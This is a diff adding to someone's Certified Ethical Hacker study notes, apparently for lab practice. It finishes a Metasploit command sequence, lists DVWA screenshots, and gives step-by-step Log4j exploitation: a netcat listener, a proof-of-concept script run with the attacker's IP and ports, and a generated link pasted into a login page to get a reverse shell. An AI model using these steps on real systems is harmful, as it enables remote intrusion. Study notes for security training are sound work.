@@ -1308,4 +1308,37 @@ Metasploit:
 
 `set TARGETURI [URL]`
 
-`set USERNAME [User] `
+`set USERNAME [User]`
+
+`run`
+
+
+**DVWA**
+
+![image](https://github.com/Dlopez86/CEH/assets/145257362/c25a7503-eb2d-4dcc-9c55-35d059dd1c91)
+
+![image](https://github.com/Dlopez86/CEH/assets/145257362/c145f236-e72a-4e64-afe1-57e4885f0584)
+
+![image](https://github.com/Dlopez86/CEH/assets/145257362/d2294a64-ab4e-4a8e-81f4-5b76a1b36851)
+
+
+**Log4j Vulnerability**
+
+`tar -xf jdk-8u202-linux-x64.tar.gz`
+
+`mv jdk1.8.0_202 /usr/bin/`
+
+`pluma poc.py` 
+
+`replace jdk1.8.0_20/bin/javac with /usr/bin/jdk1.8.0_202/bin/javac`
+
+`nc -lvp 9001`
+
+`python3 poc.py --userip [YOURIP] --webport [WEBPORT] --lport [YOURPORT]`
+
+`Copy de generated link and paste on login page.`
+
+
+
+
+
